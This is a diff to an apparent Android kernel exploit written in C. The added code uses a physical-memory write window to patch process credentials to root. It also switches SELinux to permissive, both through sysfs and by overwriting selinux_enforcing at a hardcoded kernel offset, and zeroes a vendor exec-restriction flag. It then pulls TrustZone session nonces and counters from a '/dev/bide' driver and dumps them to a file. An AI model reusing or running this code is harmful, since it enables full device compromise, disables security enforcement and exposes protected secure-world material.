@@ -334,6 +334,10 @@ int main(void){
         if(p==0){
             for(;;){
                 if(getuid()==0){
+                    { char eb[4]; memset(eb,0,sizeof eb);
+                      int ef=open("/sys/fs/selinux/enforce",O_RDONLY);
+                      if(ef>=0){ ssize_t z=read(ef,eb,1); (void)z; close(ef); }
+                      if(eb[0]!='0'){ struct timespec tw={0,100000000}; nanosleep(&tw,NULL); continue; } }
                     { int ef=open("/sys/fs/selinux/enforce",O_WRONLY);
                       if(ef>=0){ ssize_t z=write(ef,"0",1); (void)z; close(ef); } }
                     { int af=open("/proc/self/attr/current",O_WRONLY);
@@ -353,6 +357,28 @@ int main(void){
                     }
                     if(!demo){
                         demo=1;
+                        { int bf=open("/dev/bide",O_RDWR);
+                          if(bf>=0){
+                              int myp=(int)getpid();
+                              long r107=ioctl(bf,107,(unsigned long)&myp);
+                              long r110=ioctl(bf,110,(unsigned long)&myp);
+                              long r120=ioctl(bf,120,(unsigned long)&myp);
+                              printf("[BIDE] open ok 107=%ld 110=%ld 120=%ld\n",r107,r110,r120);
+                              struct { int32_t pid; uint32_t firstboot; uint8_t nonce[64]; uint64_t counter; } fb;
+                              memset(&fb,0,sizeof fb);
+                              fb.pid=(int32_t)myp;
+                              long r114=ioctl(bf,114,(unsigned long)&fb);
+                              printf("[BIDE] firstboot rc=%ld fb=%u\n",r114,(unsigned)fb.firstboot);
+                              if(r114==0 && fb.firstboot==0){
+                                  char hx[160]; int hp=0;
+                                  for(int k=0;k<64 && hp<(int)sizeof(hx)-3;k++)
+                                      hp+=snprintf(hx+hp,sizeof(hx)-hp,"%02x",fb.nonce[k]);
+                                  hx[hp]=0;
+                                  printf("[BIDE] nonce=%s cnt=%llu\n",hx,(unsigned long long)fb.counter);
+                              }
+                              close(bf);
+                          } else printf("[BIDE] open failed errno=%d\n",errno);
+                        }
                         pid_t ip=fork();
                         if(ip==0){
                             execl("/system/bin/sh","sh","-c",
@@ -688,6 +714,7 @@ int main(void){
             printf("[8] commtest pid=%u [%s] live=%d\n",pidv,cb,live);
         }
         int attempted=0, patchok=0;
+        uint32_t g_mstart=0;
         if(pid_known(pidv,mypid,kids,nk) && live){
             /* SID-preserving escalation: patch the found task cred in place.
                uid family -> 0, caps -> ones; SELinux context untouched.
@@ -716,6 +743,7 @@ int main(void){
                     best=cnt[k]; mstart=taskPA-cand[k];
                 }
             printf("[C] mstart=%08x base_hits=%d\n",mstart,best);
+            g_mstart=mstart;
             uint64_t vaoff=credv-0xffffffc000000000ULL;
             uint32_t ms[4]; int nms=0;
             ms[nms++]=mstart;
@@ -850,6 +878,92 @@ int main(void){
             else if(attempted) printf("[8] patch attempted; no root\n");
             else { printf("[8] stale/mismatch -> no write\n");
                    printf("[8] task not found in range\n"); }
+        }
+        /* ---- push further: SELinux permissive through the same phys write.
+           selinux_enforcing VA offset 0x1507200 (recovered vmlinux);
+           PA = offset + memstart_addr (self-calibrated above).  Gate on
+           reading 1 before writing, so a wrong symbol/offset is harmless. */
+        if(g_mstart){
+            uint64_t sv=(uint64_t)0x1507200u+(uint64_t)g_mstart;
+            uint64_t B2=sv&~0x1FFFFFULL;
+            uint32_t off=(uint32_t)(sv-B2);
+            printf("[X] selinux phys=%08llx\n",(unsigned long long)sv);
+            SETTLE();
+            gw_window(gpage,B2,alo&0xFFFu,ahi,0,0x7000u);
+            mprotect((void*)rb, RSTRIDE, PROT_READ);
+            mprotect((void*)rb, RSTRIDE, PROT_READ|PROT_WRITE);
+            SETTLE();
+            volatile uint32_t *sp=(volatile uint32_t*)((volatile unsigned char*)rb+off);
+            uint32_t cur=*sp;
+            printf("[X] selinux_enforcing=%u\n",cur);
+            if(cur==1u){
+                *sp=0; SETTLE();
+                printf("[X] selinux_enforcing now=%u (permissive)\n",*sp);
+            } else if(cur==0u){
+                printf("[X] already permissive\n");
+            } else {
+                printf("[X] unexpected value -> not writing\n");
+            }
+            mprotect((void*)rb, RSTRIDE, PROT_READ);
+        }
+        /* ---- PathTrust: root exec from non-trusted mounts (/data, /dev) is
+           blocked with EPERM by pathtrust_bprm_set_creds.  The gate is the
+           global int pathtrust_enforce, VA offset 0x1508fc8 (ldr at
+           pathtrust_bprm_set_creds+0x110: ffffffc001508000+0xfc8).  Zero it
+           through the same physical window so the rooted shell can exec a
+           probe from /data.  Gate on reading 1. */
+        if(g_mstart){
+            uint64_t pv=(uint64_t)0x1508fc8u+(uint64_t)g_mstart;
+            uint64_t B2=pv&~0x1FFFFFULL;
+            uint32_t off=(uint32_t)(pv-B2);
+            printf("[P] pathtrust phys=%08llx\n",(unsigned long long)pv);
+            SETTLE();
+            gw_window(gpage,B2,alo&0xFFFu,ahi,0,0x7200u);
+            mprotect((void*)rb, RSTRIDE, PROT_READ);
+            mprotect((void*)rb, RSTRIDE, PROT_READ|PROT_WRITE);
+            SETTLE();
+            volatile uint32_t *pp=(volatile uint32_t*)((volatile unsigned char*)rb+off);
+            uint32_t cur=*pp;
+            printf("[P] pathtrust_enforce=%u\n",cur);
+            if(cur==1u){
+                *pp=0; SETTLE();
+                printf("[P] pathtrust_enforce now=%u (root exec from /data)\n",*pp);
+            } else if(cur==0u){
+                printf("[P] already disabled\n");
+            } else {
+                printf("[P] unexpected value -> not writing\n");
+            }
+            mprotect((void*)rb, RSTRIDE, PROT_READ);
+        }
+        /* ---- dump candidate BIDE driver ctx globals (bide_tz.c).
+           struct _tz_globals { handle; tz { nonce {session[64]; counter}; ... } }
+           so ctx+0 is the qseecom handle and ctx+8..0x4f holds session+counter. */
+        if(g_mstart){
+            static const uint32_t CVA[9]={0x0162af18u,0x0197c6f0u,0x0197c720u,
+                0x0197c880u,0x0197c8a0u,0x0197c998u,0x0197c9a0u,0x0197ca28u,0x0197ca50u};
+            int df=open("/data/local/tmp/bide_ctx.bin",O_WRONLY|O_CREAT|O_TRUNC,0644);
+            for(int i=0;i<9;i++){
+                uint64_t v=(uint64_t)CVA[i]+(uint64_t)g_mstart;
+                uint64_t B2=v&~0x1FFFFFULL;
+                uint32_t off=(uint32_t)(v-B2);
+                SETTLE();
+                gw_window(gpage,B2,alo&0xFFFu,ahi,0,0x7100u+(uint32_t)i);
+                mprotect((void*)rb, RSTRIDE, PROT_READ);
+                mprotect((void*)rb, RSTRIDE, PROT_READ|PROT_WRITE);
+                SETTLE();
+                volatile unsigned char *bp=(volatile unsigned char*)rb+off;
+                uint64_t q0=*(volatile uint64_t*)(bp);
+                uint64_t cnt=*(volatile uint64_t*)(bp+0x48u);
+                printf("[B] i=%d vaoff=%08x q0=%016llx cnt=%llu\n",
+                       i,CVA[i],(unsigned long long)q0,(unsigned long long)cnt);
+                if(df>=0){
+                    uint32_t hdr[2]={(uint32_t)i,CVA[i]};
+                    ssize_t z=write(df,hdr,8); (void)z;
+                    z=write(df,(const void*)bp,0x100); (void)z;
+                }
+            }
+            if(df>=0) close(df);
+            mprotect((void*)rb, RSTRIDE, PROT_READ);
         }
         mprotect((void*)rb, RSTRIDE, PROT_READ);
         gw_window(gpage,0,0,0,1,0x5000u);
